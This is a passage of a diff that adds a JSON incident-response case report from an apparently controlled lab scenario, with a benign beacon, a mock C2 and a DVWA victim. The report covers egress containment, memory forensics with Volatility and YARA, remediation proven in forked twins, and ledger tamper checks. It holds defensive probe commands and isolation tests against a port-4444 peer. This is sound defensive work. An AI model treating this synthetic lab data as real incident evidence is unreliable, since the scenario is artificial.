+        "scope_statement": "vx machine egress <machine> eth0 --none cuts outbound internet only (per net device): curl to the internet times out and external DNS returns NXDOMAIN; it does NOT isolate the machine from same-network peers (they stay reachable in both directions) — use a separate network or unplug/network move for lateral isolation",
+        "verified_at": "2026-12-30T00:59:27Z"
+      }
+    },
+    {
+      "id": "remediation",
+      "kind": "remediation",
+      "title": "Prove remediation in twin (patched vs unpatched)",
+      "state": "RECORDED",
+      "status": "pass",
+      "status_detail": "patched `beacon_absent_app_200` vs unpatched `beacon_present_app_200` · original untouched=True · rollback=True",
+      "seq": 7,
+      "ledger_entry_hash": "9b1c05f739ad88939718035669de4d3fb53c404c33406790cb3577b239707d58",
+      "ledger_payload_hash": "15da92c2781f193da26a1c4f8f3143434fa474d212939371f5ae732812f0ec6f",
+      "timestamp": "2026-12-30T01:02:22Z",
+      "evidence_ids": [
+        "ev:ledger:seq:7",
+        "ev:receipt:stage-remediate.json"
+      ],
+      "timings": {
+        "fix_fork_ms": 197,
+        "proof_fork_ms": 376,
+        "unpatched_fork_ms": 202,
+        "reboot_ms": 14817,
+        "proof_avml_wall_ms": 39030
+      },
+      "metrics": [
+        {
+          "label": "Patched probe",
+          "value": "beacon_absent_app_200",
+          "unit": "",
+          "note": "pid=none bin=no cron=no app=200"
+        },
+        {
+          "label": "Unpatched probe",
+          "value": "beacon_present_app_200",
+          "unit": "",
+          "note": "pid=13461 bin=yes cron=yes app=200"
+        },
+        {
+          "label": "Patch diff sha256",
+          "value": "996fb589f2bdf63aa75b66c022db16ff2f69114a38a01dafbf3924347b63c8f4",
+          "unit": ""
+        },
+        {
+          "label": "Probe output sha256",
+          "value": "18d9dc42a39e195e52c7d829a7582075e1e4f3cedb4464c378712c81caafd010",
+          "unit": ""
+        },
+        {
+          "label": "Fix fork",
+          "value": "mch_cbbb41374fb3119c24b9 · 197 ms",
+          "unit": ""
+        },
+        {
+          "label": "Proof fork",
+          "value": "mch_ce1813d83804fd62b854 · 376 ms",
+          "unit": ""
+        },
+        {
+          "label": "Unpatched fork",
+          "value": "mch_8008219e53e6f53bcfb2 · 202 ms",
+          "unit": ""
+        },
+        {
+          "label": "Remediated point",
+          "value": "pnt_bd4e41ba8dadba529f2e",
+          "unit": ""
+        },
+        {
+          "label": "Patch",
+          "value": "zero file blocks of /opt/beacon/beacon, /tmp/beacon, /var/log/twin-beacon.log, /tmp/persistence.sh; stop beacon; zero free memory (MemAvailable - 160 MiB); remove the files + /etc/cron.d/twin-beacon; drop_caches",
+          "unit": ""
+        },
+        {
+          "label": "YARA pre-fix hits",
+          "value": 1,
+          "unit": "",
+          "note": "string hits 4819"
+        },
+        {
+          "label": "YARA patched in-memory hits",
+          "value": 1,
+          "unit": "",
+          "note": "pslist beacon rows 0 · string hits 12"
+        },
+        {
+          "label": "YARA after warm reboot hits",
+          "value": 1,
+          "unit": "",
+          "note": "reboot 14817 ms · pslist beacon rows 0 · string hits 24"
+        }
+      ],
+      "checks": [
+        {
+          "id": "probe_patched",
+          "label": "Patched proof twin fails the beacon probe",
+          "status": "pass",
+          "detail": "probe_patched_result=beacon_absent_app_200 · raw=pid=none bin=no cron=no app=200"
+        },
+        {
+          "id": "probe_unpatched",
+          "label": "Unpatched rollback twin still reproduces the finding",
+          "status": "pass",
+          "detail": "probe_unpatched_result=beacon_present_app_200 · raw=pid=13461 bin=yes cron=yes app=200"
+        },
+        {
+          "id": "probe_differential",
+          "label": "Probe differential",
+          "status": "pass",
+          "detail": "probe_differential_ok=True · probe_output_sha256=18d9dc42a39e195e52c7d829a7582075e1e4f3cedb4464c378712c81caafd010"
+        },
+        {
+          "id": "original_untouched",
+          "label": "Original machine untouched",
+          "status": "pass",
+          "detail": "original_untouched=True · pid unchanged=True · hashes unchanged=True · http 200→200"
+        },
+        {
+          "id": "rollback",
+          "label": "Rollback: fix proven in twin only, original never patched",
+          "status": "pass",
+          "detail": "rollback_ok=True · unpatched twin forked from the retained pre-fix point reproduces the finding (beacon present, app 200)"
+        },
+        {
+          "id": "yara_proof",
+          "label": "YARA/YARA-X proof on patched memory (recorded as measured, not a pass gate)",
+          "status": "pass",
+          "detail": "yara_proof_requested=True · pre_fix hits=1 · patched_in_memory hits=1 · after_reboot hits=1 · cold_boot=not recorded"
+        }
+      ],
+      "missing": [],
+      "artifact": {
+        "path": "stage-remediate.json",
+        "sha256": "939785d4436b3e3fc88430f2ad943a5c0fbba19159017a5e13d4ea4bbb8aec50",
+        "bytes": 5567
+      },
+      "receipt": {
+        "egress_rules": {
+          "fix": "eth0=none",
+          "proof": "eth0=none",
+          "unpatched": "eth0=none"
+        },
+        "event_anchor": {
+          "events_seen": 35,
+          "first_at": 7077,
+          "last_at": 7210,
+          "last_what": "changed",
+          "source": "vx cluster events --json"
+        },
+        "fix_fork_id": "mch_cbbb41374fb3119c24b9",
+        "fix_fork_ip": "10.64.0.4",
+        "fix_fork_ms": 197,
+        "guest_transport": "auto",
+        "original_checks": {
+          "api_unchanged": true,
+          "beacon_bin_sha256_after": "ee17247ab5777b52bf10b442805322c0bddcbde1134fa88487dd6e2f5136a2d3",
+          "beacon_bin_sha256_before": "ee17247ab5777b52bf10b442805322c0bddcbde1134fa88487dd6e2f5136a2d3",
+          "c2_hits_during": 79,
+          "c2_still_answering": true,
+          "cron_sha256_after": "c5cc2d3cb172970dbc847606a29b01c338b5decfc0110287a3a35f1d8f6b8d49",
+          "cron_sha256_before": "c5cc2d3cb172970dbc847606a29b01c338b5decfc0110287a3a35f1d8f6b8d49",
+          "hashes_unchanged": true,
+          "http_after": "200",
+          "http_before": "200",
+          "http_ok": true,
+          "machine_id": "mch_f2803f3e902f7cb7a5de",
+          "machine_ip": "10.64.0.3",
+          "pid_after": "13461",
+          "pid_before": "13461",
+          "pid_unchanged": true,
+          "untouched": true
+        },
+        "original_untouched": true,
+        "pass": true,
+        "patch_description": "zero file blocks of /opt/beacon/beacon, /tmp/beacon, /var/log/twin-beacon.log, /tmp/persistence.sh; stop beacon; zero free memory (MemAvailable - 160 MiB); remove the files + /etc/cron.d/twin-beacon; drop_caches",
+        "patch_diff_sha256": "996fb589f2bdf63aa75b66c022db16ff2f69114a38a01dafbf3924347b63c8f4",
+        "patch_output": "zeroed_bytes=1478225920\nafter_patch_beacon=\nafter_patch_bin=no\nafter_patch_cron=no\nafter_patch_app=200",
+        "point_id": "pnt_e2db69a6cb7fbf71d1cb",
+        "probe_differential_ok": true,
+        "probe_output_sha256": "18d9dc42a39e195e52c7d829a7582075e1e4f3cedb4464c378712c81caafd010",
+        "probe_patched_fails": true,
+        "probe_patched_raw": "pid=none bin=no cron=no app=200",
+        "probe_patched_result": "beacon_absent_app_200",
+        "probe_script": "b=$(pgrep -x beacon | head -1); f=no; [ -f /opt/beacon/beacon ] && f=yes; c=no; [ -f /etc/cron.d/twin-beacon ] && c=yes; app=$(curl -s -m 3 -o /dev/null -w \"%{http_code}\" http://127.0.0.1:8080/login.php 2>/dev/null || echo 000); echo \"pid=${b:-none} bin=$f cron=$c app=$app\"",
+        "probe_unpatched_passes": true,
+        "probe_unpatched_raw": "pid=13461 bin=yes cron=yes app=200",
+        "probe_unpatched_result": "beacon_present_app_200",
+        "proof_fork_id": "mch_ce1813d83804fd62b854",
+        "proof_fork_ip": "10.64.0.5",
+        "proof_fork_ms": 376,
+        "remediated_point_id": "pnt_bd4e41ba8dadba529f2e",
+        "rollback_check": "unpatched twin forked from the retained pre-fix point reproduces the finding (beacon present, app 200)",
+        "rollback_ok": true,
+        "unpatched_fork_id": "mch_8008219e53e6f53bcfb2",
+        "unpatched_fork_ip": "10.64.0.6",
+        "unpatched_fork_ms": 202,
+        "yara_proof": {
+          "after_reboot": {
+            "app_after_reboot": "200",
+            "avml_wall_ms": 28706,
+            "boot_id_after": "0b57ff25-2513-40c4-afb4-6656162e4c1b",
+            "boot_id_before": "0cbeced7-a181-4dbe-ba92-b69032c917c5",
+            "copyout_ms": 8347,
+            "dump_path": "/home/boxd/cases/inc-2/evidence/remediation/proof-rebooted.lime",
+            "dump_sha256": "fbabc9b6bbfecef5b28a313286999d677cd3dc9c57ceafc541bbd596321ffa36",
+            "dump_size_bytes": 2093006784,
+            "hash_match": true,
+            "probe_after_reboot": "pid=none bin=no cron=no app=200",
+            "probe_matches_patched_expect": true,
+            "pslist_beacon_rows": 0,
+            "pslist_rows": 104,
+            "reboot_ms": 14817,
+            "sha256_in_guest": "fbabc9b6bbfecef5b28a313286999d677cd3dc9c57ceafc541bbd596321ffa36",
+            "ssh_back": true,
+            "yara_rule_hits": 1,
+            "yara_string_hits": 24
+          },
+          "note": "YARA hits are recorded as measured, not as a pass gate: the patch removes the beacon log, binary and files and scrubs free memory, but freed-page/slab copies of the beacon protocol line can survive a warm reboot (P1 reboot N=1: 0 hits; incident runs: 0-1 rule hit / 1-2 string offsets after reboot). Remediation passes on the probe differential (process/files gone, app 200), original untouched, rollback, and pslist beacon 0.",
+          "patched_in_memory": {
+            "avml_sha256": "e75597dcdcaaa8475fdc61643effb050f72aaa9cff677c7271386a9781bf4460",
+            "avml_wall_ms": 39030,
+            "copyout_ms": 9417,
+            "dump_path": "/home/boxd/cases/inc-2/evidence/remediation/proof-inmemory.lime",
+            "dump_sha256": "52667920757547205738ce19386b9ec24f9f72635745ce57d88e697a1a0e0f07",
+            "dump_size_bytes": 2009120544,
+            "hash_match": true,
+            "probe": "pid=none bin=no cron=no app=200",
+            "pslist_beacon_rows": 0,
+            "pslist_rows": 104,
+            "sha256_in_guest": "52667920757547205738ce19386b9ec24f9f72635745ce57d88e697a1a0e0f07",
+            "yara_rule_hits": 1,
+            "yara_string_hits": 12
+          },
+          "pre_fix": {
+            "dump_sha256": "4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7",
+            "yara_rule_hits": 1,
+            "yara_string_hits": 4819
+          },
+          "proof_ok": true,
+          "rules": "scenario/rules/twin_beacon.yar",
+          "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+          "yara_clean_after_reboot": false,
+          "yara_clean_in_memory": false,
+          "yara_residual_after_reboot": true
+        },
+        "yara_proof_ok": true,
+        "yara_proof_requested": true
+      }
+    },
+    {
+      "id": "cold-boot-proof",
+      "kind": "remediation#cold_boot",
+      "title": "Cold-boot clean-memory proof (fresh zeroed RAM, no --point)",
+      "state": "NOT RUN",
+      "status": "not-run",
+      "status_detail": "pre-hardening case: warm-reboot YARA proof recorded (diagnostic), cold-boot proof not recorded",
+      "seq": null,
+      "ledger_entry_hash": null,
+      "ledger_payload_hash": null,
+      "timestamp": null,
+      "evidence_ids": [],
+      "timings": {},
+      "metrics": [],
+      "checks": [],
+      "missing": [
+        "cold-boot proof (yara_proof.cold_boot) not recorded"
+      ],
+      "artifact": null,
+      "receipt": null
+    },
+    {
+      "id": "self-checks",
+      "kind": "verify#tamper_checks",
+      "title": "Negative-control self-checks (tamper, truncation, #2966 marker guard)",
+      "state": "RECORDED",
+      "status": "pass",
+      "status_detail": "tamper=pass; truncation=pass",
+      "seq": null,
+      "ledger_entry_hash": null,
+      "ledger_payload_hash": null,
+      "timestamp": null,
+      "evidence_ids": [
+        "ev:file:tamper/ledger-tampered.jsonl",
+        "ev:file:tamper/ledger-truncated.jsonl"
+      ],
+      "timings": {},
+      "metrics": [],
+      "checks": [
+        {
+          "id": "tamper",
+          "label": "Tampered ledger detected",
+          "status": "pass",
+          "detail": "tamper_detected=True · code=payload_hash_mismatch · line=2 · seq=1 · artifact=tamper/ledger-tampered.jsonl"
+        },
+        {
+          "id": "truncation",
+          "label": "Tail truncation detected",
+          "status": "pass",
+          "detail": "truncation_detected=True · code=tail_truncation · seq=7 · artifact=tamper/ledger-truncated.jsonl"
+        }
+      ],
+      "missing": [],
+      "artifact": null,
+      "receipt": {
+        "tamper_detected": true,
+        "tamper_code": "payload_hash_mismatch",
+        "tamper_line": 2,
+        "tamper_seq": 1,
+        "tampered_artifact": "tamper/ledger-tampered.jsonl",
+        "truncation_detected": true,
+        "truncation_code": "tail_truncation",
+        "truncation_seq": 7,
+        "truncated_artifact": "tamper/ledger-truncated.jsonl"
+      }
+    },
+    {
+      "id": "controls",
+      "kind": "controls.log",
+      "title": "Recorded control checks (isolation, provenance, verify, tamper)",
+      "state": "NOT RUN",
+      "status": "not-run",
+      "status_detail": "no controls.log in this case directory",
+      "seq": null,
+      "ledger_entry_hash": null,
+      "ledger_payload_hash": null,
+      "timestamp": null,
+      "evidence_ids": [],
+      "timings": {},
+      "metrics": [],
+      "checks": [],
+      "missing": [
+        "controls.log"
+      ],
+      "artifact": null,
+      "receipt": null
+    },
+    {
+      "id": "anchor",
+      "kind": "checkpoint.anchor",
+      "title": "RFC 3161 external timestamp anchor",
+      "state": "NOT RUN",
+      "status": "not-run",
+      "status_detail": "no checkpoint.tsr / checkpoint.anchor.json in this case — checkpoint is signed but not externally timestamped",
+      "seq": null,
+      "ledger_entry_hash": null,
+      "ledger_payload_hash": null,
+      "timestamp": null,
+      "evidence_ids": [],
+      "timings": {},
+      "metrics": [],
+      "checks": [],
+      "missing": [
+        "checkpoint.tsr (RFC 3161 token)",
+        "checkpoint.anchor.json (anchor manifest)",
+        "pinned TSA root"
+      ],
+      "artifact": null,
+      "receipt": null
+    }
+  ],
+  "timeline": [
+    {
+      "id": "tl:ledger:0",
+      "time": "2026-12-30T00:55:55Z",
+      "source": "observer",
+      "kind": "case.open",
+      "title": "Case opened — scenario and host recorded",
+      "detail": "scenario dvwa-beacon · controlled scenario on EFI Debian 13 victim — benign beacon, mock C2, DVWA, never real malware · host twin-b · virtax 0.1.26 · victim p1-victim",
+      "evidence_ids": [
+        "ev:ledger:seq:0"
+      ],
+      "stage_id": null,
+      "state": "RECORDED",
+      "status": "pass"
+    },
+    {
+      "id": "tl:ledger:1",
+      "time": "2026-12-30T00:56:13Z",
+      "source": "host",
+      "kind": "point.captured",
+      "title": "Point captured from live original — pnt_e2db69a6cb7fbf71d1cb",
+      "detail": "pause 5 ms · point ready 2319 ms · pin wait 15156 ms · marker TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e readback=True · held guard checked=True",
+      "evidence_ids": [
+        "ev:ledger:seq:1"
+      ],
+      "stage_id": "capture",
+      "state": "RECORDED",
+      "status": "pass"
+    },
+    {
+      "id": "tl:ledger:2",
+      "time": "2026-12-30T00:56:24Z",
+      "source": "host",
+      "kind": "fork.created",
+      "title": "Fork created — mch_fa0043969cce0d947ccd (acquisition)",
+      "detail": "twin mch_fa0043969cce0d947ccd · egress eth0=none · network twin-acq-iso-1798592155 · address 10.64.0.4 · start 207 ms · disk copy 15 ms · isolation {\"dns_example_com\": \"FAIL\", \"local_service\": \"OK HTTP/1.1 200 OK\", \"peer_10.64.0.2:4444\": \"FAIL\", \"tcp_1.1.1.1:443\": \"FAIL\", \"tcp_1.1.1.1:80\": \"FAIL\"}",
+      "evidence_ids": [
+        "ev:ledger:seq:2"
+      ],
+      "stage_id": null,
+      "state": "RECORDED",
+      "status": "pass"
+    },
+    {
+      "id": "tl:ledger:3",
+      "time": "2026-12-30T00:57:30Z",
+      "source": "guest",
+      "kind": "acquisition",
+      "title": "Memory acquired inside fork — avml 0.21.0",
+      "detail": "dump 2143338528 B · sha256 4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7 · in==out True · wall 48441 ms · copy-out 10729 ms · marker occurrences 5 · provenance_ok=True",
+      "evidence_ids": [
+        "ev:ledger:seq:3"
+      ],
+      "stage_id": "acquisition",
+      "state": "RECORDED",
+      "status": "pass"
+    },
+    {
+      "id": "tl:ledger:4",
+      "time": "2026-12-30T00:58:43Z",
+      "source": "host",
+      "kind": "analysis",
+      "title": "Memory analysed — Volatility 3 2.28.2 + YARA",
+      "detail": "ground truth match=True · wall 71711 ms · peak RSS 2107988 KiB · pslist 105 rows · bash 8 rows · sockstat 231 rows · YARA 1 rule hit / 4819 string hits · analyst twin-b",
+      "evidence_ids": [
+        "ev:ledger:seq:4"
+      ],
+      "stage_id": "analysis",
+      "state": "RECORDED",
+      "status": "pass"
+    },
+    {
+      "id": "tl:replay:1:conntrack",
+      "time": "2026-12-30T00:58:50Z",
+      "source": "host",
+      "kind": "replay.conntrack",
+      "title": "Run 1 · conntrack handling",
+      "detail": "conntrack_rc=1 · method=flush · sudo -n conntrack -F per run (table emptied=false, exit 1: conntrack v1.4.8 (conntrack-tools): Operation failed: invalid parameters; conntrack-tools 1.4.8 on kernel 6.18 prints 'invalid parameters' after emptying the tab",
+      "evidence_ids": [
+        "ev:ledger:seq:5"
+      ],
+      "stage_id": "replay",
+      "state": "RECORDED",
+      "status": "pass"
+    },
+    {
+      "id": "tl:replay:1:r1",
+      "time": "2026-12-30T00:58:50Z",
+      "source": "guest",
+      "kind": "replay.branch.r1",
+      "title": "Run 1 · R1 isolated branch",
+      "detail": "mch_67eb95f6a4ed80fcfdb6 (10.64.0.4) egress eth0=none on twin-iso-r1-1798592330 · attempts 3 · answered 0 · beacon alive=True · sent_delta=0",
+      "evidence_ids": [
+        "ev:ledger:seq:5"
+      ],
+      "stage_id": "replay",
+      "state": "RECORDED",
+      "status": "pass"
+    },
+    {
+      "id": "tl:replay:1:r1b",
+      "time": "2026-12-30T00:58:50Z",
+      "source": "mock-c2",
+      "kind": "replay.branch.r1b",
+      "title": "Run 1 · R1b same-network probe still answered (egress none ≠ lateral isolation)",
+      "detail": "mch_29cb77760ae6b7bd227d (10.64.0.6) egress eth0=none on p1-open · attempts 5 · ACK lines 7 · sent_delta=5",
+      "evidence_ids": [
+        "ev:ledger:seq:5"
+      ],
+      "stage_id": "replay",
+      "state": "SIMULATED",
+      "status": "pass"
+    },
+    {
+      "id": "tl:replay:1:r2",
+      "time": "2026-12-30T00:58:50Z",
+      "source": "mock-c2",
+      "kind": "replay.branch.r2",
+      "title": "Run 1 · R2 control branch answered by mock C2",
+      "detail": "mch_dbc4dda8d93d7fef407a (10.64.0.5) egress eth0=all on p1-open · attempts 5 · ACK lines 8 · sent_delta=5",
+      "evidence_ids": [
+        "ev:ledger:seq:5"
+      ],
+      "stage_id": "replay",
+      "state": "SIMULATED",
+      "status": "pass"
+    },
+    {
+      "id": "tl:ledger:5",
+      "time": "2026-12-30T00:59:24Z",
+      "source": "host",
+      "kind": "replay",
+      "title": "Branching replay differential",
+      "detail": "runs 1 · differential 1/1 · R1 0/3 answered · R2 8/5 · R1b 7/5 · conntrack flush",
+      "evidence_ids": [
+        "ev:ledger:seq:5"
+      ],
+      "stage_id": "replay",
+      "state": "RECORDED",
+      "status": "pass"
+    },
+    {
+      "id": "tl:ledger:6",
+      "time": "2026-12-30T00:59:32Z",
+      "source": "host",
+      "kind": "containment",
+      "title": "Containment — egress all → none",
+      "detail": "flip 12 ms · curl blocked_timeout · DNS nxdomain · original HTTP 200 running=True · same-network peer reachable=True · outbound-only=True · restored=True",
+      "evidence_ids": [
+        "ev:ledger:seq:6"
+      ],
+      "stage_id": "containment",
+      "state": "RECORDED",
+      "status": "pass"
+    },
+    {
+      "id": "tl:ledger:7",
+      "time": "2026-12-30T01:02:22Z",
+      "source": "host",
+      "kind": "remediation",
+      "title": "Remediation proven in twin",
+      "detail": "patched `beacon_absent_app_200` vs unpatched `beacon_present_app_200` · original untouched=True · rollback=True · patch sha256 996fb589f2bdf63aa75b66c022db16ff2f69114a38a01dafbf3924347b63c8f4 · YARA pre-fix 1 / in-memory 1 / after warm reboot 1",
+      "evidence_ids": [
+        "ev:ledger:seq:7"
+      ],
+      "stage_id": "remediation",
+      "state": "RECORDED",
+      "status": "pass"
+    },
+    {
+      "id": "tl:remediation:warm-reboot",
+      "time": "2026-12-30T01:02:22Z",
+      "source": "guest",
+      "kind": "remediation.warm_reboot",
+      "title": "Warm-reboot YARA diagnostic (recorded as measured, not a pass gate)",
+      "detail": "reboot 14817 ms · boot_id changed=True · YARA rule hits 1 · string hits 24 · pslist beacon rows 0 · probe after reboot: pid=none bin=no cron=no app=200",
+      "evidence_ids": [
+        "ev:ledger:seq:7"
+      ],
+      "stage_id": "remediation",
+      "state": "RECORDED",
+      "status": "inconclusive"
+    }
+  ],
+  "evidence": [
+    {
+      "id": "ev:ledger:seq:0",
+      "kind": "ledger_entry",
+      "label": "Ledger seq 0 — case.open",
+      "path": "ledger.jsonl#seq=0",
+      "sha256": "8fb171b00cdd5f334678f1b0cff5b65dfde2b44e4708a1badee1bf2e60dccdd4",
+      "hash_kind": "entry_hash",
+      "bytes": 2022,
+      "present": true,
+      "stage_id": null,
+      "time": "2026-12-30T00:55:55Z",
+      "note": "prev 0000000000000000… · payload_hash 7bb933bd7a022afc… · key ec23fcac01d559a1…",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9"
+    },
+    {
+      "id": "ev:ledger:seq:1",
+      "kind": "ledger_entry",
+      "label": "Ledger seq 1 — point.captured",
+      "path": "ledger.jsonl#seq=1",
+      "sha256": "febafc23c4a6840434e6842f434bc59e7e8997b49bdc1fc39aa5aa61ae1929cb",
+      "hash_kind": "entry_hash",
+      "bytes": 1998,
+      "present": true,
+      "stage_id": "capture",
+      "time": "2026-12-30T00:56:13Z",
+      "note": "prev 8fb171b00cdd5f33… · payload_hash 7f96d23d1b9f6dbe… · key ec23fcac01d559a1…",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9"
+    },
+    {
+      "id": "ev:ledger:seq:2",
+      "kind": "ledger_entry",
+      "label": "Ledger seq 2 — fork.created",
+      "path": "ledger.jsonl#seq=2",
+      "sha256": "46a18ad8173c45ae8b2638c03fac9c8843a3634c825ac1d44d29aba12d4b97cd",
+      "hash_kind": "entry_hash",
+      "bytes": 1420,
+      "present": true,
+      "stage_id": "fork-acquisition",
+      "time": "2026-12-30T00:56:24Z",
+      "note": "prev febafc23c4a68404… · payload_hash 3a36a16b75d57a4f… · key ec23fcac01d559a1…",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9"
+    },
+    {
+      "id": "ev:ledger:seq:3",
+      "kind": "ledger_entry",
+      "label": "Ledger seq 3 — acquisition",
+      "path": "ledger.jsonl#seq=3",
+      "sha256": "22a8ecea52dcdb765d981e92d4a79ce551781843875c0172eadaa4e075290a3d",
+      "hash_kind": "entry_hash",
+      "bytes": 1873,
+      "present": true,
+      "stage_id": "acquisition",
+      "time": "2026-12-30T00:57:30Z",
+      "note": "prev 46a18ad8173c45ae… · payload_hash e11b003b7b5730ae… · key ec23fcac01d559a1…",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9"
+    },
+    {
+      "id": "ev:ledger:seq:4",
+      "kind": "ledger_entry",
+      "label": "Ledger seq 4 — analysis",
+      "path": "ledger.jsonl#seq=4",
+      "sha256": "877a08d2ffdf1f11932f3111d9088a73a53ea2d7ff33f03544c83d0ce315e90a",
+      "hash_kind": "entry_hash",
+      "bytes": 4916,
+      "present": true,
+      "stage_id": "analysis",
+      "time": "2026-12-30T00:58:43Z",
+      "note": "prev 22a8ecea52dcdb76… · payload_hash aedc74161bec9f87… · key ec23fcac01d559a1…",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9"
+    },
+    {
+      "id": "ev:ledger:seq:5",
+      "kind": "ledger_entry",
+      "label": "Ledger seq 5 — replay",
+      "path": "ledger.jsonl#seq=5",
+      "sha256": "87abcee205a5d8dc04a6e929f5a6198323aaf1e2e94f40a949632f59672282d1",
+      "hash_kind": "entry_hash",
+      "bytes": 5523,
+      "present": true,
+      "stage_id": "replay",
+      "time": "2026-12-30T00:59:24Z",
+      "note": "prev 877a08d2ffdf1f11… · payload_hash 80d6311cd7ae4df4… · key ec23fcac01d559a1…",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9"
+    },
+    {
+      "id": "ev:ledger:seq:6",
+      "kind": "ledger_entry",
+      "label": "Ledger seq 6 — containment",
+      "path": "ledger.jsonl#seq=6",
+      "sha256": "6a7d3ac004b047943dd6fd09118ea99792cde8c02597c3c75716aaf7b0ae03e8",
+      "hash_kind": "entry_hash",
+      "bytes": 3014,
+      "present": true,
+      "stage_id": "containment",
+      "time": "2026-12-30T00:59:32Z",
+      "note": "prev 87abcee205a5d8dc… · payload_hash 6eb43572e66c050f… · key ec23fcac01d559a1…",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9"
+    },
+    {
+      "id": "ev:ledger:seq:7",
+      "kind": "ledger_entry",
+      "label": "Ledger seq 7 — remediation",
+      "path": "ledger.jsonl#seq=7",
+      "sha256": "9b1c05f739ad88939718035669de4d3fb53c404c33406790cb3577b239707d58",
+      "hash_kind": "entry_hash",
+      "bytes": 5266,
+      "present": true,
+      "stage_id": "remediation",
+      "time": "2026-12-30T01:02:22Z",
+      "note": "prev 6a7d3ac004b04794… · payload_hash 15da92c2781f193d… · key ec23fcac01d559a1…",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9"
+    },
+    {
+      "id": "ev:checkpoint",
+      "kind": "checkpoint",
+      "label": "Signed Merkle checkpoint",
+      "path": "checkpoint.json",
+      "sha256": "6545415ccf735059d5334f167f989d59b1835a126907277adf55925f5096c1e3",
+      "hash_kind": "file_sha256",
+      "bytes": 472,
+      "present": true,
+      "stage_id": null,
+      "time": null,
+      "note": "tree_size 8 · head_seq 7 · root e6ab5adeb4f2722e… · checkpoint_hash 9c3c2205d982a4f9…",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    },
+    {
+      "id": "ev:pubkey",
+      "kind": "pubkey",
+      "label": "Pinned case public key",
+      "path": "case.pub",
+      "sha256": "9254e70985a97d9936e5b8d857c2506cd9947a3eeb4f9fe42837e59d1ae0909e",
+      "hash_kind": "file_sha256",
+      "bytes": 65,
+      "present": true,
+      "stage_id": null,
+      "time": null,
+      "note": "Ed25519 public key ec23fcac01d559a1… · fingerprint ec397a6b30e4c65f (pinned out-of-band)",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    },
+    {
+      "id": "ev:receipt:stage-acquire.json",
+      "kind": "stage_receipt",
+      "label": "Stage receipt stage-acquire.json",
+      "path": "stage-acquire.json",
+      "sha256": "ca2682174ef359c0b432008d219a49a6a2e7d3367d038c5e03f8dd5a34993a4b",
+      "hash_kind": "file_sha256",
+      "bytes": 1666,
+      "present": true,
+      "stage_id": "acquisition",
+      "time": null,
+      "note": "ledger seq 3 · entry_hash 22a8ecea52dcdb765d981e92d4a79ce551781843875c0172eadaa4e075290a3d",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    },
+    {
+      "id": "ev:receipt:stage-analyze.json",
+      "kind": "stage_receipt",
+      "label": "Stage receipt stage-analyze.json",
+      "path": "stage-analyze.json",
+      "sha256": "e99dd3b982b51c021ed58b73ff585c5dbb1a6a77bc7ec1b08a1a20213a94f147",
+      "hash_kind": "file_sha256",
+      "bytes": 5683,
+      "present": true,
+      "stage_id": "analysis",
+      "time": null,
+      "note": "ledger seq 4 · entry_hash 877a08d2ffdf1f11932f3111d9088a73a53ea2d7ff33f03544c83d0ce315e90a",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    },
+    {
+      "id": "ev:receipt:stage-capture.json",
+      "kind": "stage_receipt",
+      "label": "Stage receipt stage-capture.json",
+      "path": "stage-capture.json",
+      "sha256": "35c284db1b7dafe5997364a24e93e813e43c4054e672e513e84ed821976543f0",
+      "hash_kind": "file_sha256",
+      "bytes": 2154,
+      "present": true,
+      "stage_id": "capture",
+      "time": null,
+      "note": "ledger seq 1 · entry_hash febafc23c4a6840434e6842f434bc59e7e8997b49bdc1fc39aa5aa61ae1929cb",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    },
+    {
+      "id": "ev:receipt:stage-contain.json",
+      "kind": "stage_receipt",
+      "label": "Stage receipt stage-contain.json",
+      "path": "stage-contain.json",
+      "sha256": "994de789f4e40e7f6ba526ed9af9c7b2c20350bce36c15d5f6c9775f3ac7c128",
+      "hash_kind": "file_sha256",
+      "bytes": 3155,
+      "present": true,
+      "stage_id": "containment",
+      "time": null,
+      "note": "ledger seq 6 · entry_hash 6a7d3ac004b047943dd6fd09118ea99792cde8c02597c3c75716aaf7b0ae03e8",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    },
+    {
+      "id": "ev:receipt:stage-fork.json",
+      "kind": "stage_receipt",
+      "label": "Stage receipt stage-fork.json",
+      "path": "stage-fork.json",
+      "sha256": "514568851431b874ed2c60ee8522da805f9b3606e114958691ac34a08edfc1f3",
+      "hash_kind": "file_sha256",
+      "bytes": 1233,
+      "present": true,
+      "stage_id": "fork-acquisition",
+      "time": null,
+      "note": "ledger seq 2 · entry_hash 46a18ad8173c45ae8b2638c03fac9c8843a3634c825ac1d44d29aba12d4b97cd",
+      "excerpt": null,
+      "match": null,
+      "file_sha256": null
+    },
+    {
+      "id": "ev:receipt:stage-remediate.json",
+      "kind": "stage_receipt",
+      "label": "Stage receipt stage-remediate.json",
+      "path": "stage-remediate.json",
+      "sha256": "939785d4436b3e3fc88430f2ad943a5c0fbba19159017a5e13d4ea4bbb8aec50",
